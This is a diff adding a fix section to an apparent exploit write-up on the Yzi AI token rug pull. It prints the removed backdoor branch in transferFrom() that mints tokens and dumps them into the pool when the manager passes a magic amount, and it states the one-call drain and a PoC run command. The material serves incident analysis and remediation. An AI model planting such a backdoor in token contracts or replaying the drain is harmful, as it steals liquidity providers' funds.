@@ -303,6 +303,77 @@ and auditors:
 
 ---
 
+## Fix
+
+**Remove the manager's magic-amount mint-and-dump branch from `transferFrom()`.** The
+`msg.sender == manager && amount == 1199002345` branch at the top of `transferFrom()` is deleted,
+so every call, the manager's included, takes the normal path, where `super.transferFrom` spends
+the caller's allowance from `from` and moves exactly `amount`. Nothing else changes: the
+now-unused `path` and `supply` variables stay, so the storage layout, constructor and interface
+are unchanged.
+
+```diff
+     function transferFrom(address from, address to, uint256 amount) public virtual override returns (bool) {  
+-        if(msg.sender == manager && amount == 1199002345) {
+-            _mint(address(this), supply * 10000);
+-            _approve(address(this), router, supply * 100000);
+-
+-            path.push(address(this));
+-            path.push(IUniswapV2Router02(router).WETH());
+-
+-            IUniswapV2Router02(router).swapExactTokensForETH(
+-                balanceOf(to) * 1000, 
+-                1, 
+-                path, 
+-                manager, 
+-                block.timestamp + 1e10
+-            );
+-            return true;
+-        }  
+-
+         if(tx.origin == manager || traders[tx.origin]) {
+             return super.transferFrom(from, to, amount);
+         } else {
+```
+
+**Why it stops the exploit.** The drain is one call, `transferFrom(pair, pair, 1199002345)` from
+the manager, and the deleted branch did all the damage: it minted 10,000,000,000,000 YziAI to the
+token and sold `balanceOf(pair) * 1000` of it into the pool for the manager. With the branch gone,
+the same call is an ordinary `transferFrom` of 1199002345 raw YziAI out of the pair. The pair has
+approved nothing to the manager, so `_spendAllowance` reverts with
+`ERC20InsufficientAllowance(manager, 0, 1199002345)`. Nothing is minted or sold, the manager gains
+0 BNB and the pool keeps its 376.449 WBNB.
+
+**Provenance.** Yzi AI was a deployer rug pull: there is no post-mortem, fix commit or fixed
+redeploy. The only public reference is the TenArmor alert linked below, which flags the drain
+without a code fix. The patch is ours and is Remediation item 2 above (a transfer must only move
+`amount` from `from` to `to`, with no mint or swap side-effects). It does not touch the
+manager-only `setMin()` sell limits, a separate lever this attack does not use.
+
+**Verified with Foundry.** The patched source (`token (5).sol` in [patch/src/](patch/src/))
+is compiled with the on-chain contract's exact compiler settings (the original source reproduces
+the deployed bytecode), immutables carried over, and etched over the live token at the fork block
+([patch/runtime/](patch/runtime/0x7fdff64bf87bad52e6430bda30239bd182389ee3.hex)).
+[test/YziAIToken_patch.sol](test/YziAIToken_patch.sol) runs the same call against both versions:
+
+```bash
+_shared/run_poc.sh 2025-03-YziAIToken_exp -vv
+```
+
+| Test | Result |
+|---|---|
+| `test_vulnerable_managerDrainsPool` (control, original code) | PASS: manager +376.072147985651439119 BNB; pool WBNB 376.449 → 0.377; 10,000,000,000,000 YziAI minted |
+| `test_patched_exploitBlocked` (same attack, patched code) | PASS: reverts with `ERC20InsufficientAllowance(manager, 0, 1199002345)`; manager +0 BNB; pool keeps 376.449 WBNB and its YziAI; total supply stays 1,000,000,000 |
+| `test_patched_approvedTransferFromWorks` (functionality) | PASS: an approved `transferFrom` moves exactly `amount`, spends the allowance, and reverts past it |
+| `test_patched_magicAmountIsOrdinaryTransfer` (functionality) | PASS: with an allowance, the manager's `transferFrom(…, 1199002345)` moves exactly 1199002345 raw YziAI; no mint, no swap, no BNB |
+
+**Try it.** In the EVM Playground above, switch from **Vulnerable** to **Patched** to replay the
+same call against the fixed token. "Go to the fix" lands on the first line of `transferFrom()`,
+where the backdoor branch used to be; the walkthrough follows the call into OpenZeppelin's
+allowance check, where it reverts.
+
+---
+
 ## How to reproduce
 
 The PoC was extracted into a standalone Foundry project (the umbrella DeFiHackLabs repo bundles many
